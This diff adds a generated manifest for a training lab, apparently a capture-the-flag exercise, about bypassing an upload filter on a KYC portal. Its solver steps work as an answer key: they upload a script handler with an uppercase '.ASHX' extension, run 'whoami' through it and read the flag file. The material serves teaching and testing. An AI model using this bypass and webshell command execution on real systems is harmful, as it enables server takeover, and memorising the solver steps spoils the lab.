@@ -1,0 +1,42 @@
+# Generated from platform/labs/Web/web-3-5-webshell-upload-filter-bypass/lab.yaml by scripts/generate-lab-manifests.py.
+# Do not edit by hand; change the lab definition or the generator.
+lab_id: web-3-5-webshell-upload-filter-bypass
+track: Web
+difficulty: intermediate
+source: platform/labs/Web/web-3-5-webshell-upload-filter-bypass/lab.yaml
+expected_services:
+- port: 80
+  protocol: tcp
+- port: 8080
+  protocol: tcp
+health_timeout_seconds: 60
+solver:
+  image: ocr-tester:latest
+  command: /tests/web-3-5-webshell-upload-filter-bypass.sh
+  steps:
+  - name: KYC portal health endpoint responds
+    command: curl -s -o /dev/null -w '%{http_code}' http://{target.webapp}:8080/health
+    expect: '200'
+  - name: A lowercase script extension is rejected
+    command: curl -s -X POST --data-urlencode 'customer=CUS-777777' --data-urlencode 'filename=x.ashx' --data-urlencode 'content=probe' http://{target.webapp}:8080/kyc/upload
+    expect: decision=rejected
+  - name: An uppercase ASHX filename is accepted
+    command: curl -s -X POST --data-urlencode 'customer=CUS-777777' --data-urlencode 'filename=y.ASHX' --data-urlencode 'content=probe' http://{target.webapp}:8080/kyc/upload
+    expect: decision=accepted saved=/uploads/kyc/CUS-777777/y.ASHX
+  - name: The uploaded handler runs commands as the web application pool
+    command: curl -s 'http://{target.webapp}:8080/uploads/kyc/CUS-777777/y.ASHX?c=whoami'
+    expect: MizanPay
+  - name: The incident access log records the accepted ASHX upload and execution
+    command: curl -s http://{target.webapp}:8080/logs/incident | grep -o 'y.ASHX?c=whoami' | head -n 1
+    expect: y.ASHX?c=whoami
+  - name: The handler reads the flag file next to it
+    command: curl -s --get --data-urlencode 'c=cat flag.txt' http://{target.webapp}:8080/uploads/kyc/CUS-777777/y.ASHX
+    expect: '{flag}'
+expected_flag_count: 1
+expected_flag: '{flag}'
+forbidden_networks:
+- control-plane
+- database
+- other-learners
+max_memory_mb: 384
+max_cpu: 0.4
